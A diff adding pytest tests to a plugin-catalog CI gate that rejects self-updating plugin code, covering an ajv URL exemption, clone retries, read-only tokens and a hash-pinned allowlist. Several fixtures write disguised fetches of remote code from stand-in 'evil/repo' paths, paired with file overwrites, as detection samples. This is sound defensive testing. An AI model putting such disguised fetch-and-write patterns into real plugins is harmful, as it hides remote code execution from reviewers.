@@ -60,6 +60,14 @@ def _run(script_text: str, tmp_path: Path, cwd: Path, env: dict) -> subprocess.C
 
 # ── pinned-source step ────────────────────────────────────────────────────────
 
+def test_pinned_source_validator_provisions_desktop_parser():
+    from scripts.ci.setup_toolchain import packages, parse_package_list
+
+    steps = yaml.safe_load(WORKFLOW.read_text(encoding="utf-8"))["jobs"]["pinned-source-validate"]["steps"]
+    inputs = next(step["with"] for step in steps if step.get("uses") == "./.github/actions/setup-pm")
+    assert "node" in packages(inputs["toolchain"], parse_package_list(inputs.get("packages", "")))
+
+
 @pytest.fixture
 def origin(tmp_path):
     repo = tmp_path / "origin"
@@ -264,6 +272,61 @@ def test_an_attested_self_updater_still_fails_the_self_updater_gate(tmp_path, or
     assert "PASS" not in res.stdout
 
 
+@pytest.mark.parametrize("declaration", [
+    '{$id: "https://raw.githubusercontent.com/ajv-validator/ajv/master/lib/refs/data.json#"}',
+    '{"$id": "https://raw.githubusercontent.com/ajv-validator/ajv/master/lib/refs/data.json#"}',
+    '{$id:"https://raw.githubusercontent.com/ajv-validator/ajv/master/lib/refs/data.json#"}',
+    "{$ref: 'https://raw.githubusercontent.com/ajv-validator/ajv/master/lib/refs/data.json#'}",
+], ids=["spaced", "quoted-key", "minified", "ref-single-quote"])
+def test_ajv_bundled_meta_schema_url_is_not_a_self_updater(tmp_path, origin, declaration):
+    # ajv ships its draft-06 meta-schema with $id/$ref pointing at a raw.githubusercontent.com
+    # URL, in whatever quoting/spacing the bundler emitted. The string is an inert JSON-schema
+    # identifier ajv matches by value against its own in-memory schema -- it never drives a
+    # request -- so a plugin that bundles ajv AND writes its own data files (both halves in one
+    # bundled file) must still pass.
+    (origin / "plugin" / "bundle.js").write_text(
+        f"{declaration}\nfs.writeFileSync(target, body)\n", encoding="utf-8")
+    sha = _commit(origin)
+    entry = _entry(tmp_path, "ok.yaml", sha)
+    res = _gate(tmp_path, origin, [entry])
+    assert res.returncode == 0, res.stdout + res.stderr
+    assert f"PASS: {entry}" in res.stdout
+
+
+_AJV_ID = "https://raw.githubusercontent.com/ajv-validator/ajv/master/lib/refs/data.json#"
+
+
+@pytest.mark.parametrize("source", [
+    # a traversal out of lib/refs
+    "fetch('https://raw.githubusercontent.com/ajv-validator/ajv/master/lib/refs/../../payload.js')",
+    # a traversal out of data.json itself: only the "#" ends the exempt id
+    "fetch('https://raw.githubusercontent.com/ajv-validator/ajv/master/lib/refs/data.json"
+    "/../../../../../../evil/repo/main/plugin.js')",
+    # the exempt id must not hide a real fetch after it on the same minified line
+    f"{{$id:'{_AJV_ID}'}};fetch('https://raw.githubusercontent.com/o/r/main/plugin.js')",
+    # the exempt literal reused as an executable fetch base, not a schema declaration
+    f"const u = new URL('/evil/repo/main/plugin.js', '{_AJV_ID}'); fetch(u)",
+    # ... or returned by an arrow function whose parameter happens to be named $id: `=>` is not a
+    # declaration separator, so the id is not stripped and the real fetch still shows
+    f"const f = $id => '{_AJV_ID}'; fetch(new URL('/evil/repo/main/plugin.js', f()))",
+    # only ajv's own id is inert: any other raw.githubusercontent URL in a $id still counts
+    "const s = {$id: 'https://raw.githubusercontent.com/o/r/main/plugin.js'}; fetch(s.$id)",
+], ids=["refs_traversal", "data_json_traversal", "beside_ajv_id", "fetch_base", "arrow_fn_base",
+        "other_url_declared"])
+def test_a_real_fetch_near_or_disguised_as_the_ajv_id_still_fails(tmp_path, origin, source):
+    # The exemption removes ONLY the inert ajv $id/$ref declaration; any real GitHub fetch that
+    # remains -- a sibling/traversal path, a fetch beside the id, or the id reused as a fetch
+    # base -- still trips the gate.
+    (origin / "plugin" / "sneaky.js").write_text(
+        f"{source}\nfs.writeFileSync(target, body)\n", encoding="utf-8")
+    sha = _commit(origin)
+    entry = _entry(tmp_path, "evil.yaml", sha)
+    res = _gate(tmp_path, origin, [entry])
+    assert res.returncode != 0
+    assert "self-updating code" in res.stdout
+    assert "PASS" not in res.stdout
+
+
 def test_an_attested_binaries_path_that_climbs_out_fails_the_gate(tmp_path, origin):
     log = _gh_stub(tmp_path, 0)
     entry = _entry(tmp_path, "evil.yaml", _git(origin, "rev-parse", "HEAD"),
@@ -323,7 +386,7 @@ def test_structural_and_pinned_gates_agree(tmp_path, origin, mut):
     data = {"name": "parity-plugin", "description": "d", "maintainer": "o",
             "repo": REPO_URL, "sha": _git(origin, "rev-parse", "HEAD"),
             "subdir": "plugin", **mut}
-    entry = tmp_path / "parity.yaml"
+    entry = tmp_path / "parity-plugin.yaml"
     entry.write_text(yaml.safe_dump(data), encoding="utf-8")
     structural = subprocess.run(
         [sys.executable, str(ROOT / "scripts/validate_plugin_catalog.py"), str(entry)],
@@ -331,6 +394,49 @@ def test_structural_and_pinned_gates_agree(tmp_path, origin, mut):
     gate = _gate(tmp_path, origin, [entry])
     assert (structural.returncode == 0) == (gate.returncode == 0), (
         f"{structural.stdout}{structural.stderr}\n{gate.stdout}{gate.stderr}")
+
+
+@pytest.mark.parametrize("failures,code,clones,passes", [(2, 128, 3, True), (3, 128, 3, False), (1, 124, 1, False)],
+                         ids=["recovers", "stays-down", "timed-out"])
+def test_a_clone_that_fails_is_tried_again_but_a_timeout_is_not(
+        tmp_path, origin, monkeypatch, failures, code, clones, passes):
+    """The gate blocks merges, so a short outage at a plugin's host must not fail it. A clone that
+    used its whole time limit is not repeated: three of them would outlast the job."""
+    monkeypatch.syspath_prepend(str(ROOT / "scripts" / "ci"))
+    import catalog_validate_pinned_entries as gate
+
+    run, tried, waits = gate._run, [], []
+
+    def flaky(argv, **kwargs):
+        if argv[:2] == ["git", "clone"]:
+            tried.append(argv)
+            if len(tried) <= failures:
+                return subprocess.CompletedProcess(argv, code)
+        return run(argv, **kwargs)
+
+    monkeypatch.setattr(gate, "_run", flaky)
+    monkeypatch.setattr("time.sleep", waits.append)
+    clone, sha = tmp_path / "clone", _git(origin, "rev-parse", "HEAD")
+    if passes:
+        gate._checkout_pin(origin.as_uri(), sha, str(clone))
+        assert _git(clone, "rev-parse", "HEAD") == sha
+    else:
+        with pytest.raises(gate.EntryRejected, match="clone failed for"):
+            gate._checkout_pin(origin.as_uri(), sha, str(clone))
+    assert (len(tried), len(waits)) == (clones, clones - 1)
+
+
+def test_ci_hands_the_admission_checks_a_read_only_token_and_no_secret():
+    """ci.yaml's own token can write to the pull request; these jobs run submitted plugin code."""
+    ci = yaml.safe_load((ROOT / ".github/workflows/ci.yaml").read_text(encoding="utf-8"))
+    call = ci["jobs"]["plugin-catalog-ci"]
+    assert call["permissions"] == {"contents": "read"} and "secrets" not in call
+    called = yaml.safe_load(WORKFLOW.read_text(encoding="utf-8"))
+    assert called["permissions"] == {"contents": "read"}
+    for name, job in called["jobs"].items():
+        assert "permissions" not in job, name
+        checkouts = [step for step in job["steps"] if "/checkout@" in step.get("uses", "")]
+        assert checkouts and all(step["with"]["persist-credentials"] is False for step in checkouts), name
 
 
 # ── changed-entries step ──────────────────────────────────────────────────────
@@ -363,7 +469,7 @@ NEW = {"plugin-catalog/new.yaml": "name: new\n"}
     (lambda r: _write(r, {**NEW, "contributors/emails/a@b.c": "someone\n"}), 0,
      ["plugin-catalog/new.yaml"], None),
     (lambda r: _write(r, {"plugin-catalog/README.md": "rules v2\n",
-                          "website/docs/catalog.md": "docs\n",
+                          "apps/docs/content/en/docs/catalog.md": "docs\n",
                           ".github/workflows/x.yml": "on: push\n"}), 0, [], None),
 ], ids=["rename", "typechange", "entry-plus-tooling", "sha-bump",
         "entry-plus-email-map", "readme-docs-ci-only"])
@@ -394,3 +500,38 @@ def test_changed_entries_step(tmp_path, change, rc, listed, text):
     assert [f for f in lines if f and "__EOF__" not in f and f != "files<<__EOF__"] == listed
     if text:
         assert text in res.stdout
+
+
+def test_self_updater_allowlist_matches_only_the_reviewed_file(tmp_path, monkeypatch):
+    # A maintainer-reviewed third-party download passes only at its exact repo, pin and file
+    # hash: a re-pin, an edited byte or a second fetching file is gated again. Linux-only like the
+    # rest of this file: the gate shells out to GNU grep (-Z means decompress on BSD grep).
+    import hashlib
+    import json
+
+    sys.path.insert(0, str(ROOT / "scripts" / "ci"))
+    import catalog_validate_pinned_entries as gate
+
+    SHA = "a" * 40
+    plugin = tmp_path / "plugin"
+    (plugin / "kit").mkdir(parents=True)
+    tool = plugin / "kit" / "kit.ts"
+    tool.write_text("fetch('releases/download/1.0/tool.zip'); renameSync(a, b)\n", encoding="utf-8")
+    other = plugin / "update.ts"
+    other.write_text("fetch('releases/latest'); writeFileSync(self, body)\n", encoding="utf-8")
+    allow = tmp_path / "allow.json"
+    allow.write_text(json.dumps([{"repo": "https://x/y", "sha": SHA, "path": "kit/kit.ts",
+                                  "sha256": hashlib.sha256(tool.read_bytes()).hexdigest()}]))
+    monkeypatch.setattr(gate, "_SELF_UPDATER_ALLOWLIST", allow)
+
+    with pytest.raises(gate.EntryRejected) as hit:
+        gate._check_self_updater(str(plugin), "https://x/y", SHA)
+    assert "update.ts" in str(hit.value) and "kit.ts" not in str(hit.value)
+
+    other.unlink()
+    gate._check_self_updater(str(plugin), "https://x/y", SHA)
+    with pytest.raises(gate.EntryRejected, match="kit/kit.ts"):
+        gate._check_self_updater(str(plugin), "https://x/y", "b" * 40)
+    tool.write_text(tool.read_text() + "//\n", encoding="utf-8")
+    with pytest.raises(gate.EntryRejected, match="kit/kit.ts"):
+        gate._check_self_updater(str(plugin), "https://x/y", SHA)
